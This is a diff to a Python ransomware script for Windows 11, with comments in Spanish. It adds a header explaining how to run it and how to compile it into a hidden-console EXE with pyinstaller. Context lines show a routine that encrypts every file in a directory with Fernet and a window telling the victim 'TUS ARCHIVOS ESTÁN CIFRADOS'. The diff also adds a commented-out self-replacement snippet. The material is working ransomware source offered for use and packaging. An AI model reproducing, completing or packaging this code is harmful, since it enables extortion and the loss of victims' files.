@@ -1,4 +1,10 @@
 
+# ============================================================
+#  RANSOMWARE PARA WINDOWS 11
+#  Ejecutar con: python ransom.py
+#  Compilar a EXE: pyinstaller --onefile --noconsole ransom.py
+# ============================================================
+
 import os, sys, glob, shutil, time
 from cryptography.fernet import Fernet
 from tkinter import Tk, Label, Frame, StringVar, filedialog, messagebox
@@ -66,7 +72,7 @@ def mostrar_ventana():
     f   = tkfont.Font(family="Segoe UI", size=14, weight="bold")
     fs  = tkfont.Font(family="Consolas",  size=9)
 
-    Label(root, text="  TUS ARCHIVOS ESTÁN CIFRADOS ggs lol",
+    Label(root, text="🔒  TUS ARCHIVOS ESTÁN CIFRADOS",
           font=f, fg="#e94560", bg="#1a1a2e").pack(pady=(30, 8))
 
     msg = (
@@ -94,3 +100,11 @@ if __name__ == "__main__":
     os.chdir(os.path.dirname(sys.executable if getattr(sys, "frozen", False) else __file__))
     n = cifrar_todos()
     print(f"[OK] {n} archivos cifrados.")
+
+    # opcional: borrar el .exe original (comenta si quieres conservar)
+    # self = sys.executable
+    # if getattr(sys, "frozen", False):
+    #     os.replace(self, self + ".tmp")  # se reescribe en la próxima ejecución
+
+    mostrar_ventana()
+```
